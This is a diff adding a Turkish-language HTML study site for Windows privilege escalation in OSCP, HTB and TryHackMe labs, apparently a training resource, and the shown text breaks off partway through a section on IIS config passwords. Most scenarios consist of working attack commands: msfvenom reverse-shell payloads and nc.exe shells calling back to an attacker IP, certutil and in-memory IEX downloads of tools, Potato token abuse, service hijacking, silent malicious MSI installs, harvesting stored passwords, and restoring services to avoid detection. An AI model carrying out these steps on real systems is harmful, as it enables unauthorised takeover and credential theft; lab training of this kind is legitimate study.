@@ -1,0 +1,1721 @@
+<!doctype html>
+<html lang="tr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Windows PrivEsc Akademi</title>
+  <meta name="description" content="OSCP / HTB / TryHackMe için senaryo bazlı, adım adım Windows yetki yükseltme rehberi — her komutuyla.">
+  <link rel="stylesheet" href="css/styles.css">
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🪟</text></svg>">
+</head>
+<body>
+  <header class="topbar">
+    <button class="menu-btn" id="menuBtn" aria-label="Menü">☰</button>
+    <a class="brand" data-go="home" href="#/home">
+      <span class="logo">⬆</span>
+      <span>Win<b>PrivEsc</b> <span class="sub">Akademi</span></span>
+    </a>
+    <div class="search-wrap">
+      <span class="ico">🔍</span>
+      <input id="search" type="text" placeholder="Komut / teknik ara… (certutil, seimpersonate, unquoted)" autocomplete="off" spellcheck="false">
+      <span class="kbd">/</span>
+    </div>
+    <div class="header-right">
+      <span class="tag">OSCP</span><span class="tag">HTB</span><span class="tag">THM</span>
+    </div>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" id="sidebar"></aside>
+    <main class="content" id="content"></main>
+  </div>
+
+  <div class="backdrop"></div>
+  <div id="toast"></div>
+
+  <!-- ================= İÇERİK VERİTABANI (markdown) ================= -->
+<script type="text/markdown" data-id="method" data-group="method" data-title="Metodoloji ve Genel Akış" data-tags="metodoloji, akış, checklist, yaklaşım" data-summary="Sıfır yetkili shell'den SYSTEM'e giden genel yol haritası ve düşünme şekli.">
+Düşük yetkili bir shell aldın (`whoami` → `iis apppool\web` veya `nt service\...` veya normal bir kullanıcı). Hedef: **NT AUTHORITY\SYSTEM** veya yerel **Administrator**. Bu site, o yola giden her vektörü senaryo senaryo anlatır.
+
+## Altın Kural: Önce Enumeration, Sonra İstismar
+PrivEsc'in %90'ı doğru bilgiyi toplamaktır. Acele edip rastgele exploit denemek yerine sistematik bakarsan vektör neredeyse her zaman önüne çıkar.
+
+> tip: Sırayı şöyle aklında tut: **Ben kimim → Neye dokunabilirim → Sistemde ne yanlış yapılandırılmış → Hangisi beni SYSTEM yapar.**
+
+## Adım Adım Yol Haritası
+
+1. **Kim olduğunu öğren** — `whoami /priv` ve `whoami /groups`. Bu iki komut tek başına senaryoların yarısını belirler.
+2. **Otomatik tarama at** — winPEAS / PowerUp / Seatbelt. Bunlar saniyeler içinde "kırmızı" bulguları listeler.
+3. **Bulgulara göre vektör seç** (aşağıdaki karar tablosu).
+4. **Payload hazırla** (msfvenom / nc / .msi / sahte servis exe).
+5. **Dosyayı hedefe transfer et** (`certutil`, PowerShell, SMB — bkz. Yardımcı Komutlar).
+6. **Tetikle ve SYSTEM shell'i yakala.**
+7. **Proof topla:** `type C:\Users\Administrator\Desktop\proof.txt`
+
+## Karar Tablosu — Hangi bulgu hangi senaryoya gider?
+
+| Enumeration bulgusu | Git → Senaryo |
+| --- | --- |
+| `whoami /priv` içinde **SeImpersonatePrivilege** | Potato saldırısı (S1) |
+| `whoami /priv` içinde **SeBackupPrivilege** | SAM/SYSTEM dump (S7) |
+| Servis yolu tırnaksız + boşluklu (`C:\Program Files\...`) | Unquoted Service Path (S2) |
+| `accesschk` servis için `SERVICE_CHANGE_CONFIG` diyor | Zayıf Servis İzinleri (S3) |
+| Servis exe'sine yazma yetkin var | Servis Binary değiştir (S4) |
+| `AlwaysInstallElevated = 0x1` | Kötü amaçlı MSI (S5) |
+| `cmdkey /list` / `unattend.xml` / Autologon kayıtlı şifre | Kayıtlı Kimlik Bilgileri (S6) |
+| `systeminfo` eski/yamasız çekirdek | Kernel Exploit (S8) |
+| SYSTEM olarak çalışan yazılabilir zamanlanmış görev | Scheduled Task (S9) |
+| Servis eksik DLL'i yazılabilir yolda arıyor | DLL Hijacking (S10) |
+
+## Pratik İpuçları (sınav/lab)
+- Her zaman **iki shell** aç: biri çalışırken diğerini yedek tut.
+- Komutları çalıştırmadan önce **çıktıyı bir dosyaya** da yaz (`> out.txt`), kaybetme.
+- `cmd.exe` yerine mümkünse **PowerShell** kullan; ama bazı eski hedeflerde `cmd` daha stabildir.
+- winPEAS çıktısındaki **kırmızı + sarı** satırlar = doğrudan ilgilenmen gereken yerler.
+- Bir vektör çalışmadıysa panikleme; tabloda sıradakine geç. OSCP'de genelde **tek** doğru yol vardır.
+
+> warn: Bu içerik yalnızca **yetkili** ortamlar (kendi lab'in, OSCP/PG, HTB, THM, izinli pentest) içindir. İzinsiz sistemlerde kullanmak suçtur.
+</script>
+
+<script type="text/markdown" data-id="enum-manual" data-group="enum" data-title="Manuel Enumeration (tam komut listesi)" data-tags="enumeration, whoami, systeminfo, net user, tasklist, ipconfig, manuel" data-summary="Sisteme dair her şeyi elle toplama: kullanıcı, sistem, ağ, servis, yazılım, dosya.">
+Otomatik araç çalışmadığında veya araç indiremediğinde bu komutlar her şeyi verir. Sırayla geç.
+
+## 1) Ben kimim? (en kritik iki komut)
+```cmd
+whoami
+whoami /priv
+whoami /groups
+whoami /all
+```
+> tip: `whoami /priv` çıktısında **Enabled** ya da **Disabled** fark etmez — privilege listede varsa çoğu zaman istismar edilebilir. SeImpersonate, SeBackup, SeRestore, SeTakeOwnership, SeLoadDriver, SeDebug gördüysen ilgili Privilege bölümüne git.
+
+## 2) Sistem bilgisi (kernel exploit için şart)
+```cmd
+systeminfo
+hostname
+echo %USERNAME%
+ver
+```
+PowerShell ile OS sürümü:
+```powershell
+[System.Environment]::OSVersion.Version
+Get-CimInstance Win32_OperatingSystem | select Caption,Version,OSArchitecture,BuildNumber
+```
+> note: `systeminfo` çıktısını kaydet — Kernel Exploit senaryosunda Windows Exploit Suggester'a vereceksin.
+
+## 3) Kullanıcılar ve gruplar
+```cmd
+net user
+net user Administrator
+net localgroup
+net localgroup Administrators
+query user
+```
+Domain ortamındaysan:
+```cmd
+net user /domain
+net group /domain
+net group "Domain Admins" /domain
+```
+
+## 4) Ağ bilgisi
+```cmd
+ipconfig /all
+arp -a
+route print
+netstat -ano
+```
+> tip: `netstat -ano` ile sadece localhost'a (127.0.0.1) bağlı portları ara — bunlar dışarıdan görünmeyen, port-forward ile ulaşıp istismar edebileceğin iç servisler olabilir.
+
+## 5) Çalışan process ve servisler
+```cmd
+tasklist /svc
+tasklist /v
+sc query
+wmic service get name,displayname,pathname,startmode
+```
+PowerShell:
+```powershell
+Get-Process | Select-Object Name,Id,Path
+Get-CimInstance Win32_Service | select Name,State,StartName,PathName
+```
+> note: `StartName` = `LocalSystem` olan servisler SYSTEM yetkisiyle koşar; bunların yapılandırması/binary'si zayıfsa direkt SYSTEM olursun.
+
+## 6) Yamalar ve kurulu yazılımlar
+```cmd
+wmic qfe get Caption,Description,HotFixID,InstalledOn
+wmic product get name,version
+dir "C:\Program Files"
+dir "C:\Program Files (x86)"
+```
+
+## 7) İlginç dosyalar ve kayıtlı şifreler
+Şifre içerebilecek dosyaları tara:
+```cmd
+findstr /si password *.txt *.ini *.config *.xml
+findstr /spin "password" *.*
+```
+```powershell
+Get-ChildItem -Path C:\ -Include *.txt,*.ini,*.config,*.xml,*.kdbx -File -Recurse -ErrorAction SilentlyContinue | Select-String -Pattern "password","pwd","secret"
+```
+Klasik dosyalar:
+```cmd
+dir /s /b C:\unattend.xml C:\Windows\Panther\Unattend.xml C:\Windows\Panther\Unattend\Unattended.xml
+type C:\Windows\System32\sysprep\sysprep.xml
+```
+PowerShell geçmişi (çok sık unutulan şifre kaynağı):
+```powershell
+type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
+```
+
+## 8) Hızlı "düşük asılı meyve" kontrolleri
+```cmd
+cmdkey /list
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+```
+
+> tip: Bütün bu adımlar uzun gelirse panikleme: çoğu zaman **winPEAS** (sonraki bölüm) hepsini saniyeler içinde tarayıp kırmızıyla işaretler. Manuel komutlar, araç indiremediğin veya AV araca takıldığı zaman hayat kurtarır.
+</script>
+
+<script type="text/markdown" data-id="enum-auto" data-group="enum" data-title="Otomatik Enumeration Araçları" data-tags="winpeas, powerup, seatbelt, sharpup, watson, sherlock, accesschk, jaws, enumeration" data-summary="winPEAS, PowerUp, Seatbelt, SharpUp ve diğerlerini indirme + çalıştırma.">
+Bu araçlar saniyeler içinde yüzlerce kontrolü yapar. Önce indir (bkz. Yardımcı Komutlar → Dosya Transferi), sonra çalıştır.
+
+## winPEAS — #1 tercih
+Tüm yapılandırma hatalarını tarar, kırmızı/sarı renkle önceliklendirir.
+
+İndir (saldırgan makinende hazırla, sonra hedefe transfer et):
+```bash
+# Kali tarafında
+locate winPEASx64.exe
+# yoksa indir:
+wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/winPEASx64.exe
+```
+Hedefte çalıştır:
+```cmd
+.\winPEASx64.exe
+.\winPEASx64.exe quiet cmd fast
+```
+.NET yoksa bat sürümü:
+```cmd
+winPEAS.bat
+```
+> tip: Çıktı çok uzun olur. `winPEASx64.exe > peas.txt` ile dosyaya yaz, sonra `findstr` ile "red", servis, AlwaysInstallElevated gibi anahtarları ara. Renkler kaybolmasın istersen ANSI destekli terminal kullan.
+
+## PowerUp.ps1 — PowerShell tabanlı, klasik OSCP aracı
+```powershell
+# Belleğe yükle (diske yazmadan):
+IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.5/PowerUp.ps1')
+Invoke-AllChecks
+```
+Diskten:
+```powershell
+powershell -ep bypass
+. .\PowerUp.ps1
+Invoke-AllChecks
+```
+PowerUp'ın doğrudan istismar fonksiyonları da var:
+```powershell
+Get-ModifiableServiceFile        # binary'si değiştirilebilen servisler
+Get-UnquotedService              # tırnaksız servis yolları
+Write-ServiceBinary -Name 'svc' -Path 'C:\out.exe'   # sahte exe üret
+Invoke-ServiceAbuse -Name 'svc' -UserName 'lab\low' # servisle admin'e ekle
+```
+
+## Seatbelt / SharpUp (C#, .NET)
+```cmd
+Seatbelt.exe -group=all
+SharpUp.exe audit
+```
+
+## Watson / Sherlock — eksik yama (kernel) bulucu
+```powershell
+# Sherlock (eski ama hızlı)
+. .\Sherlock.ps1
+Find-AllVulns
+```
+```cmd
+Watson.exe
+```
+
+## accesschk.exe (Sysinternals) — izin denetiminin İsviçre çakısı
+Servis izinleri, dosya/klasör yazma yetkisi kontrolü için kritik. (Eski v5.02 sürümü EULA sormadan çalışır, lab için ideal.)
+```cmd
+# "Authenticated Users" hangi servisleri değiştirebiliyor?
+accesschk.exe /accepteula -uwcqv "Authenticated Users" *
+accesschk.exe /accepteula -uwcqv "Everyone" *
+# Belli bir servisin izinleri:
+accesschk.exe /accepteula -ucqv SERVISADI
+# Yazılabilir klasörler:
+accesschk.exe /accepteula -uwdqs "Users" c:\
+accesschk.exe /accepteula -uwqs "Users" c:\*.*
+```
+
+> warn: Araçları diske atmak AV'ye yakalanabilir. Yakalanırsan: (1) belleğe yükleyen PowerUp/`IEX` yöntemini dene, (2) aracı yeniden adlandır, (3) manuel enumeration'a düş. OSCP lab'lerinde AV genelde kapalıdır.
+
+## Hangi sırayla?
+1. `winPEASx64.exe quiet fast` — genel resim.
+2. `whoami /priv` çıktısını winPEAS doğrulasın.
+3. PowerUp `Invoke-AllChecks` — servis odaklı ikinci görüş.
+4. Bulgulara göre ilgili senaryoya geç.
+</script>
+<script type="text/markdown" data-id="s1-seimpersonate" data-group="scenario" data-title="SeImpersonatePrivilege → SYSTEM (Potato)" data-difficulty="Kolay" data-tags="seimpersonate, potato, printspoofer, godpotato, juicypotato, token, iis, mssql, service account" data-summary="Servis hesabındasın ve SeImpersonatePrivilege açık. Potato saldırısıyla SYSTEM ol.">
+> info: **Ne zaman bu senaryo?** `whoami` çıktın `iis apppool\...`, `nt service\mssqlserver`, `local service`, `network service` gibi bir **servis hesabı** ise ve `whoami /priv` içinde **SeImpersonatePrivilege** varsa. OSCP/HTB'de webshell veya MSSQL `xp_cmdshell` ile foothold aldığında en sık görülen yoldur.
+
+## Adım 1 — Privilege'i doğrula
+```cmd
+whoami
+whoami /priv
+```
+Çıktıda şunu görmelisin:
+```text
+SeImpersonatePrivilege        Impersonate a client after authentication   Enabled
+```
+> win: Bu satır varsa SYSTEM olman neredeyse garanti. "Potato" ailesinden bir araç bu yetkiyi kötüye kullanarak SYSTEM token'ı taklit eder.
+
+## Adım 2 — Hangi Potato? (karar)
+- **PrintSpoofer** → Windows Server 2016/2019, Win10. En temiz ve güvenilir. **İlk tercih.**
+- **GodPotato** → 2012R2'den 2022'ye, Win8-11. Çok geniş uyumluluk. PrintSpoofer çalışmazsa buna geç.
+- **JuicyPotato** → eski (Server 2016 öncesi, Windows 10 1809 öncesi). CLSID gerektirir.
+- **RoguePotato** → JuicyPotato yamalandığında, OXID resolver ile.
+
+## Adım 3 — Aracı transfer et
+Saldırgan makinende dosyayı hazırla, hedefe gönder (detay: Yardımcı Komutlar → Dosya Transferi):
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/PrintSpoofer64.exe C:\Windows\Temp\ps.exe
+```
+ya da PowerShell:
+```powershell
+iwr http://10.10.14.5/PrintSpoofer64.exe -OutFile C:\Windows\Temp\ps.exe
+```
+
+## Adım 4a — PrintSpoofer ile SYSTEM
+Doğrudan komut çalıştır (whoami ile test):
+```cmd
+C:\Windows\Temp\ps.exe -i -c "cmd /c whoami"
+```
+İnteraktif SYSTEM shell:
+```cmd
+C:\Windows\Temp\ps.exe -i -c cmd
+```
+Reverse shell olarak (önce Kali'de `nc -lvnp 443` aç, nc.exe'yi de transfer et):
+```cmd
+C:\Windows\Temp\ps.exe -c "C:\Windows\Temp\nc.exe 10.10.14.5 443 -e cmd"
+```
+
+## Adım 4b — GodPotato ile SYSTEM (PrintSpoofer çalışmazsa)
+.NET sürümünü kontrol et, uygun binary'yi kullan (GodPotato-NET4.exe genelde uyar):
+```cmd
+GodPotato-NET4.exe -cmd "cmd /c whoami"
+GodPotato-NET4.exe -cmd "C:\Windows\Temp\nc.exe 10.10.14.5 443 -e cmd"
+```
+
+## Adım 4c — JuicyPotato (eski sistemler)
+```cmd
+JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c C:\Windows\Temp\nc.exe 10.10.14.5 443 -e cmd" -t * -c {CLSID}
+```
+> tip: CLSID listesi için: ohpe.it/juicy-potato/CLSID/ — hedef OS sürümüne uygun, `NT AUTHORITY\SYSTEM` döndüren bir CLSID seç. Çalışmazsa başka CLSID dene.
+
+## Adım 5 — SYSTEM'i doğrula ve proof al
+```cmd
+whoami
+type C:\Users\Administrator\Desktop\proof.txt
+```
+> win: `nt authority\system` gördüysen iş bitti. Kalıcılık istiyorsan yeni bir admin kullanıcı ekle (bkz. Yardımcı Komutlar → RDP/Kullanıcı ekleme).
+
+## Sorun Giderme
+- "The operation completed successfully" ama shell yok → reverse shell hedefi (IP/port) yanlış ya da `nc` transfer edilmemiş.
+- PrintSpoofer hata veriyor → GodPotato'ya geç (daha geniş uyumlu).
+- Hiçbiri çalışmıyor ama SeImpersonate var → `RoguePotato` (OXID resolver, `-r` ile saldırgan IP) dene.
+</script>
+
+<script type="text/markdown" data-id="s2-unquoted" data-group="scenario" data-title="Unquoted Service Path → SYSTEM" data-difficulty="Orta" data-tags="unquoted service path, service, sc, msfvenom, tırnaksız servis yolu, system" data-summary="Tırnaksız + boşluklu yolda çalışan bir servisin arama sırasını kötüye kullanarak SYSTEM ol.">
+> info: **Ne zaman bu senaryo?** Bir servisin `BINARY_PATH_NAME` değeri **tırnak içinde değil** ve yol **boşluk** içeriyor (ör. `C:\Program Files\My App\service.exe`). Windows yolu boşluklardan parçalara ayırıp sırayla dener: `C:\Program.exe`, sonra `C:\Program Files\My.exe`, sonra... Yazma yetkin olan bir ara dizine sahte exe koyarsan servis seninkini çalıştırır.
+
+## Adım 1 — Tırnaksız yolları bul
+```cmd
+wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\\" | findstr /i /v """
+```
+Daha okunaklı (PowerShell):
+```powershell
+Get-CimInstance Win32_Service | Where-Object { $_.PathName -notmatch '"' -and $_.PathName -match ' ' -and $_.PathName -notmatch 'C:\\Windows' } | Select-Object Name,PathName,StartName
+```
+PowerUp ile tek satır:
+```powershell
+Get-UnquotedService
+```
+Örnek bulgu:
+```text
+Name      : unquotedsvc
+PathName  : C:\Program Files\Unquoted Path Service\Common Files\unquotedpathservice.exe
+StartName : LocalSystem
+```
+
+## Adım 2 — Hangi dizine yazabilirim?
+Servis yolundaki her ara klasörü test et. Bizim örnekte ele geçirme adayları:
+`C:\Program.exe`, `C:\Program Files\Unquoted.exe`, `C:\Program Files\Unquoted Path Service\Common.exe`
+```cmd
+accesschk.exe /accepteula -uwdq "C:\Program Files\Unquoted Path Service\"
+accesschk.exe /accepteula -uwdq "C:\"
+```
+PowerUp bunu da otomatik yapar; `ModifiablePath` alanına bak.
+> tip: En sık yazılabilir olan ara klasördür (uygulamanın kendi klasörü). Hangi parçaya yazabiliyorsan, dosya adı **bir sonraki boşluğa kadarki kelime + .exe** olmalı. `Common Files\...` için dosya adı `Common.exe`.
+
+## Adım 3 — Kötü amaçlı exe üret
+Reverse shell payload'u:
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f exe -o Common.exe
+```
+İstersen sadece admin kullanıcı ekleyen basit bir exe (msfvenom):
+```bash
+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f exe -o Common.exe
+```
+
+## Adım 4 — Transfer et ve doğru yere koy
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/Common.exe "C:\Program Files\Unquoted Path Service\Common.exe"
+```
+Yazma iznini doğrula (dosya oluştuysa tamam).
+
+## Adım 5 — Servisi yeniden başlat (tetikle)
+Önce Kali'de dinleyiciyi aç: `nc -lvnp 443`
+```cmd
+sc stop unquotedsvc
+sc start unquotedsvc
+```
+Yetkin yoksa servisi durdurup başlatmaya, makineyi yeniden başlatabiliyorsan:
+```cmd
+shutdown /r /t 0
+```
+> note: Servisi start/stop yetkin olmayabilir. `sc qc unquotedsvc` ile START_TYPE = AUTO_START ise reboot sonrası otomatik tetiklenir. Reboot yetkin (SeShutdownPrivilege) varsa kullan.
+
+## Adım 6 — SYSTEM shell
+```cmd
+whoami
+type C:\Users\Administrator\Desktop\proof.txt
+```
+> win: nc dinleyicine SYSTEM shell düştüyse tamamdır.
+
+## Sorun Giderme
+- Servis "başladı ama hemen durdu" hatası verir — normal! Senin exe servis protokolü konuşmuyor, ama çalışmadan önce payload tetiklenir. Shell'in düşmüş olmalı.
+- Shell hemen kapanıyorsa: `msfvenom` ile `windows/x64/...` yerine mimari uyumlu olanı seç ve payload'u bir process'e migrate et ya da `windows/exec` ile kalıcı kullanıcı ekle.
+</script>
+
+<script type="text/markdown" data-id="s3-service-perms" data-group="scenario" data-title="Zayıf Servis İzinleri (sc config) → SYSTEM" data-difficulty="Kolay" data-tags="service permissions, sc config, binpath, accesschk, SERVICE_CHANGE_CONFIG, insecure service" data-summary="Servisin yapılandırmasını değiştirme yetkin var; binPath'i değiştirip SYSTEM komut çalıştır.">
+> info: **Ne zaman bu senaryo?** Bir servis üzerinde `SERVICE_CHANGE_CONFIG` veya `SERVICE_ALL_ACCESS` yetkin var. Yani servisin çalıştırdığı komutu (`binPath`) değiştirebiliyorsun. Servis SYSTEM olarak koştuğundan, senin komutun da SYSTEM koşar.
+
+## Adım 1 — Değiştirebildiğin servisleri bul
+```cmd
+accesschk.exe /accepteula -uwcqv "Authenticated Users" *
+accesschk.exe /accepteula -uwcqv "Everyone" *
+accesschk.exe /accepteula -uwcqv "%USERNAME%" *
+```
+İlgilendiğin çıktı:
+```text
+RW daclsvc
+        SERVICE_CHANGE_CONFIG
+```
+PowerUp eşdeğeri:
+```powershell
+Get-ModifiableService
+```
+
+## Adım 2 — Servisin mevcut yapılandırmasını incele
+```cmd
+sc qc daclsvc
+```
+`SERVICE_START_NAME : LocalSystem` görmelisin (SYSTEM olarak koşuyor → işimize yarar).
+
+## Adım 3 — binPath'i kötü amaçlı komutla değiştir
+En hızlısı: doğrudan admin kullanıcı ekleyen bir komut yerleştir.
+```cmd
+sc config daclsvc binpath= "net localgroup administrators lowpriv /add"
+```
+> warn: `binpath=` ile `"` arasındaki **boşluk şart**. `binpath= "..."` doğru, `binpath="..."` yanlış. Aynı kural `sc` tüm parametrelerinde geçerli.
+
+Reverse shell istiyorsan (nc transfer edilmiş olmalı, Kali'de `nc -lvnp 443`):
+```cmd
+sc config daclsvc binpath= "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443"
+```
+
+## Adım 4 — Servisi tetikle
+```cmd
+sc stop daclsvc
+sc start daclsvc
+```
+
+## Adım 5 — Sonucu al
+```cmd
+net localgroup administrators
+```
+`lowpriv` artık Administrators üyesi. Yeni bir oturum (yeni shell / RunAs / RDP) ile admin yetkisi gelir.
+```cmd
+whoami /groups
+```
+> win: Reverse shell yöntemini seçtiysen nc dinleyicine doğrudan SYSTEM shell düşer.
+
+## Önemli notlar
+- Kullanıcıyı admin yaptıysan **token yenilenmeli**: ya yeni RDP oturumu aç, ya `RunAs`, ya da reverse shell yöntemini tercih et (anında SYSTEM).
+- İşin bitince servisi eski haline getir: `sc config daclsvc binpath= "ESKİ_YOL"` (lab hijyeni / tespit edilmemek için).
+- `sc start` "1053: servis zamanında yanıt vermedi" hatası verebilir — yine de komut çalışır.
+</script>
+<script type="text/markdown" data-id="s4-service-binary" data-group="scenario" data-title="Zayıf Servis Binary İzinleri → SYSTEM" data-difficulty="Kolay" data-tags="service binary, file permissions, writable exe, accesschk, replace binary, system" data-summary="Servisin çalıştırdığı .exe dosyasının üzerine yazma yetkin var; dosyayı kendi payload'unla değiştir.">
+> info: **Ne zaman bu senaryo?** Servisin **binary dosyasının kendisine** (ör. `C:\Program Files\App\service.exe`) yazma yetkin var. Yapılandırmayı değiştiremesen de dosyanın üzerine yazabiliyorsan, servis senin payload'unu SYSTEM olarak çalıştırır.
+
+## Adım 1 — Yazılabilir servis binary'lerini bul
+```cmd
+accesschk.exe /accepteula -quvw "C:\Program Files\File Permissions Service\filepermservice.exe"
+```
+Toplu tarama (Users yazabildiği exe'ler):
+```cmd
+accesschk.exe /accepteula -uwqs Users c:\*.exe
+accesschk.exe /accepteula -uwqs "Authenticated Users" c:\*.exe
+```
+PowerUp tek satır:
+```powershell
+Get-ModifiableServiceFile
+```
+İlgilenilen çıktı: `RW C:\Program Files\File Permissions Service\filepermservice.exe FILE_ALL_ACCESS`.
+
+## Adım 2 — Bu binary hangi servise ait, SYSTEM mi koşuyor?
+```cmd
+sc qc filepermsvc
+```
+`SERVICE_START_NAME : LocalSystem` → uygun.
+
+## Adım 3 — Orijinali yedekle, payload üret
+```cmd
+copy "C:\Program Files\File Permissions Service\filepermservice.exe" C:\Windows\Temp\filepermservice.bak
+```
+Payload (admin ekle ya da reverse shell):
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f exe -o filepermservice.exe
+# veya:
+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f exe -o filepermservice.exe
+```
+PowerUp ile sahte servis exe de üretebilirsin:
+```powershell
+Write-ServiceBinary -Name 'filepermsvc' -Path "C:\Program Files\File Permissions Service\filepermservice.exe"
+```
+
+## Adım 4 — Dosyanın üzerine yaz (transfer)
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/filepermservice.exe "C:\Program Files\File Permissions Service\filepermservice.exe"
+```
+
+## Adım 5 — Tetikle
+Kali'de `nc -lvnp 443`, sonra:
+```cmd
+sc stop filepermsvc
+sc start filepermsvc
+```
+Start yetkin yoksa ve START_TYPE=AUTO ise: reboot bekle / tetikle.
+
+## Adım 6 — Doğrula
+```cmd
+whoami
+net localgroup administrators
+```
+> win: SYSTEM shell düştü veya kullanıcın admin oldu. İşin bitince yedeği geri koy: `copy C:\Windows\Temp\filepermservice.bak "...\filepermservice.exe"`.
+
+> tip: S3 (sc config) yapılandırmayı, S4 (bu senaryo) dosyayı değiştirir. accesschk'te servis adının yanında `RW` görürsen S3, dosya yolunun yanında `RW`/`FILE_ALL_ACCESS` görürsen S4'tür.
+</script>
+
+<script type="text/markdown" data-id="s5-aie" data-group="scenario" data-title="AlwaysInstallElevated → SYSTEM (MSI)" data-difficulty="Kolay" data-tags="alwaysinstallelevated, msi, msfvenom, msiexec, registry, system" data-summary="İki registry anahtarı 1 ise her .msi paketi SYSTEM yetkisiyle kurulur; kötü amaçlı MSI hazırla.">
+> info: **Ne zaman bu senaryo?** Hem HKLM hem HKCU altındaki `AlwaysInstallElevated` değeri **0x1**. Bu durumda herhangi bir kullanıcı `.msi` paketini SYSTEM yetkisiyle kurabilir. Kötü amaçlı bir MSI hazırlayıp `msiexec` ile çalıştırırsın.
+
+## Adım 1 — İki anahtarı da doğrula (İKİSİ de 1 olmalı)
+```cmd
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+```
+Beklenen:
+```text
+AlwaysInstallElevated    REG_DWORD    0x1
+```
+PowerUp ile:
+```powershell
+Get-RegistryAlwaysInstallElevated
+```
+> warn: SADECE biri 1 ise işe yaramaz. İkisi de `0x1` olmalı.
+
+## Adım 2 — Kötü amaçlı MSI üret
+Reverse shell (mimari uyumuna dikkat — çoğu 64-bit):
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f msi -o evil.msi
+```
+Sadece admin kullanıcı eklemek istersen:
+```bash
+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f msi -o evil.msi
+```
+
+## Adım 3 — MSI'yi transfer et
+```cmd
+certutil -urlcache -split -f http://10.10.14.5/evil.msi C:\Windows\Temp\evil.msi
+```
+```powershell
+iwr http://10.10.14.5/evil.msi -OutFile C:\Windows\Temp\evil.msi
+```
+
+## Adım 4 — Sessizce kur (tetikle)
+Kali'de `nc -lvnp 443`, sonra:
+```cmd
+msiexec /quiet /qn /i C:\Windows\Temp\evil.msi
+```
+- `/quiet /qn` → kullanıcı arayüzü yok, sessiz.
+- `/i` → install.
+
+## Adım 5 — Doğrula
+```cmd
+whoami
+net localgroup administrators
+```
+> win: nc'ye SYSTEM shell düştü veya kullanıcın admin oldu.
+
+## Sorun Giderme
+- MSI kurulmuyor / hata → `msiexec /i C:\Windows\Temp\evil.msi` (sessiz bayraklar olmadan) deneyip hatayı oku.
+- Shell hemen kapanıyor → `windows/exec` ile admin ekleme yöntemine geç, sonra yeni oturumla admin'e gir.
+- PowerUp shortcut: `Write-UserAddMSI` ile hazır bir MSI üretip GUI'de "Create user" diyebilirsin.
+</script>
+
+<script type="text/markdown" data-id="s6-stored-creds" data-group="scenario" data-title="Kayıtlı Kimlik Bilgileri → Admin" data-difficulty="Orta" data-tags="cmdkey, runas, autologon, unattend, credentials, saved password, savecred, registry" data-summary="Sistemde saklı şifreleri bul (cmdkey, Autologon, unattend.xml) ve yetkili kullanıcıya geç.">
+> info: **Ne zaman bu senaryo?** Sistemde bir yerde **kayıtlı kimlik bilgisi** var: `cmdkey` saklı parola, Winlogon Autologon şifresi, `unattend.xml`/`sysprep` dosyaları, ya da config dosyaları. Bunları bulup admin kullanıcının kimliğine bürünürsün.
+
+## Kaynak 1 — Windows Credential Manager (cmdkey)
+Kayıtlı kimlik var mı?
+```cmd
+cmdkey /list
+```
+`Administrator` gibi bir hedef için saklı kimlik görürsen şifreyi göremezsin ama **kullanabilirsin**:
+```cmd
+runas /savecred /user:Administrator "cmd /c whoami > C:\Windows\Temp\who.txt"
+```
+Reverse shell olarak (nc transfer edilmiş, Kali'de `nc -lvnp 443`):
+```cmd
+runas /savecred /user:Administrator "C:\Windows\Temp\nc.exe -e cmd 10.10.14.5 443"
+```
+> win: `runas /savecred` ile saklı admin kimliğiyle komut çalıştırdın = admin shell.
+
+## Kaynak 2 — Winlogon Autologon (registry'de açık şifre)
+```cmd
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+```
+`DefaultUserName`, `DefaultPassword`, `DefaultDomainName` değerlerine bak. Şifre açık metin olabilir.
+PowerUp:
+```powershell
+Get-RegistryAutoLogon
+```
+Bulduğun parolayla:
+```cmd
+runas /user:Administrator cmd
+```
+
+## Kaynak 3 — Unattend / Sysprep dosyaları
+```cmd
+dir /s /b C:\unattend.xml C:\Windows\Panther\Unattend.xml C:\Windows\Panther\Unattended.xml C:\Windows\System32\sysprep\sysprep.xml C:\Windows\System32\sysprep\unattend.xml
+```
+İçindeki `<Password>` Base64 olabilir; çöz:
+```bash
+echo 'QmFzZTY0U2lmcmU=' | base64 -d
+```
+
+## Kaynak 4 — Genel şifre avı (dosyalar, registry)
+```cmd
+findstr /si password *.xml *.ini *.txt *.config
+reg query HKLM /f password /t REG_SZ /s
+reg query HKCU /f password /t REG_SZ /s
+```
+PuTTY saklı oturum şifreleri:
+```cmd
+reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s
+```
+PowerShell geçmişi:
+```powershell
+type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
+```
+
+## Kaynak 5 — IIS / web config bağlantı şifreleri
+```cmd
+type C:\inetpub\wwwroot\web.config
+dir /s /b web.config
